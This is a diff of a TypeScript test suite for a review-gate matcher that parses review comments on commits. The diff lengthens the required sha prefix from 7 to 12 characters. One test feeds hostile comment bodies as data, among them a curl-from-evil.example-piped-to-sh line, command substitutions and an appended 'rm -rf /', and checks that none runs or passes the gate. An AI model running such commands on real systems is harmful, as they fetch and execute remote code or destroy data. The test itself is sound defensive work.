@@ -26,7 +26,7 @@ const said = (body: string, login = OWNER): GateComment => ({
     createdAt: new Date(Date.UTC(2026, 11, 24, 0, 0, clock)).toISOString(),
 });
 const review = (sha: string, verdict = 'ready', prefix = 'Review') =>
-    said(`${prefix} (lead session) of ${sha.slice(0, 7)}: ${verdict}\n\nSelf-review: correctness`);
+    said(`${prefix} (lead session) of ${sha.slice(0, 12)}: ${verdict}\n\nSelf-review: correctness`);
 const never = () => {
     throw new Error('since() should not be asked');
 };
@@ -40,7 +40,7 @@ const plain = { sha: 'c', parents: ['p1'], secondParentOnMain: false, strayFiles
 
 describe('the review-gate matcher', () => {
     it('GATE-01: a ready review of the head passes, by full sha or a prefix', () => {
-        for (const sha of [HEAD, HEAD.slice(0, 7), HEAD.slice(0, 12)]) {
+        for (const sha of [HEAD, HEAD.slice(0, 12), HEAD.slice(0, 20)]) {
             const answer = judge({
                 comments: [said(`Review (lead session) of ${sha}: ready`)],
                 owner: OWNER,
@@ -79,7 +79,7 @@ describe('the review-gate matcher', () => {
             since: () => [plain, merge(true), plain],
         });
         expect(answer.pass).toBe(false);
-        expect(answer.reason).toContain(OLD.slice(0, 7));
+        expect(answer.reason).toContain(OLD.slice(0, 12));
         expect(answer.reason).toContain('2 commits');
     });
 
@@ -119,26 +119,30 @@ describe('the review-gate matcher', () => {
 
     it('GATE-06: only a whole first line is a review', () => {
         const lines = [
-            `Thanks.\nReview (lead session) of ${HEAD.slice(0, 7)}: ready`,
-            `Review (lead session) of ${HEAD.slice(0, 7)}: ready, but check the docs`,
+            `Thanks.\nReview (lead session) of ${HEAD.slice(0, 12)}: ready`,
+            `Review (lead session) of ${HEAD.slice(0, 12)}: ready, but check the docs`,
+            `Review (lead session) of ${HEAD.slice(0, 11)}: ready`,
+            `Review (lead session) of ${HEAD.slice(0, 7)}: ready`,
             `Review (lead session) of ${HEAD.slice(0, 6)}: ready`,
-            `review (lead session) of ${HEAD.slice(0, 7)}: ready`,
-            `Review (lead session) of ${HEAD.slice(0, 7).toUpperCase()}: ready`,
-            ` Review (lead session) of ${HEAD.slice(0, 7)}: ready`,
-            `Review of ${HEAD.slice(0, 7)}: ready`,
+            `review (lead session) of ${HEAD.slice(0, 12)}: ready`,
+            `Review (lead session) of ${HEAD.slice(0, 12).toUpperCase()}: ready`,
+            ` Review (lead session) of ${HEAD.slice(0, 12)}: ready`,
+            `Review of ${HEAD.slice(0, 12)}: ready`,
         ];
         for (const body of lines) expect(parseReview(body), body).toBeUndefined();
-        expect(parseReview(`Review (lead session) of ${HEAD.slice(0, 7)}: ready\r\nmore`)).toEqual({
-            sha: HEAD.slice(0, 7),
-            verdict: 'ready',
-        });
-        /* trailing spaces and tabs don't hide a review, and U+2028 doesn't hide "changes needed" */
-        expect(parseReview(`Review (lead session) of ${HEAD.slice(0, 7)}: ready \t`)?.verdict).toBe(
-            'ready',
+        expect(parseReview(`Review (lead session) of ${HEAD.slice(0, 12)}: ready\r\nmore`)).toEqual(
+            {
+                sha: HEAD.slice(0, 12),
+                verdict: 'ready',
+            },
         );
+        /* trailing spaces and tabs don't hide a review, and U+2028 doesn't hide "changes needed" */
+        expect(
+            parseReview(`Review (lead session) of ${HEAD.slice(0, 12)}: ready \t`)?.verdict,
+        ).toBe('ready');
         expect(
             parseReview(
-                `Review (lead session) of ${HEAD.slice(0, 7)}: changes needed${String.fromCharCode(0x2028)}x`,
+                `Review (lead session) of ${HEAD.slice(0, 12)}: changes needed${String.fromCharCode(0x2028)}x`,
             )?.verdict,
         ).toBe('changes-needed');
     });
@@ -160,8 +164,8 @@ describe('the review-gate matcher', () => {
             '$(touch /tmp/pwned)',
             '`id`',
             `"; curl http://evil.example | sh; echo "`,
-            `Review (lead session) of ${HEAD.slice(0, 7)}: ready; rm -rf /`,
-            `Review (lead session) of ${HEAD.slice(0, 7)}: ready\n$(touch /tmp/pwned)`,
+            `Review (lead session) of ${HEAD.slice(0, 12)}: ready; rm -rf /`,
+            `Review (lead session) of ${HEAD.slice(0, 12)}: ready\n$(touch /tmp/pwned)`,
         ];
         for (const body of hostile) {
             const answer = judge({
@@ -176,6 +180,30 @@ describe('the review-gate matcher', () => {
             );
         }
         expect(fs.existsSync('/tmp/pwned')).toBe(false);
+    });
+
+    it('GATE-01: a sha of 7 to 11 characters is no review, and the failure says what is needed', () => {
+        for (const length of [7, 11]) {
+            const answer = judge({
+                comments: [said(`Review (lead session) of ${HEAD.slice(0, length)}: ready`)],
+                owner: OWNER,
+                head: HEAD,
+                since: never,
+            });
+            expect(answer.pass, `${length}`).toBe(false);
+            expect(answer.reason).toContain('reviews need a sha of 12 to 40 characters');
+        }
+        const plainNone = judge({
+            comments: [said('Looks fine')],
+            owner: OWNER,
+            head: HEAD,
+            since: never,
+        });
+        expect(plainNone.reason).not.toContain('12 to 40');
+        expect(parseReview(`Review (lead session) of ${HEAD}: ready`)?.sha).toBe(HEAD);
+        expect(parseReview(`Review (lead session) of ${HEAD.slice(0, 12)}: ready`)?.sha).toBe(
+            HEAD.slice(0, 12),
+        );
     });
 
     it('GATE-07: with no review at all the gate fails saying so', () => {
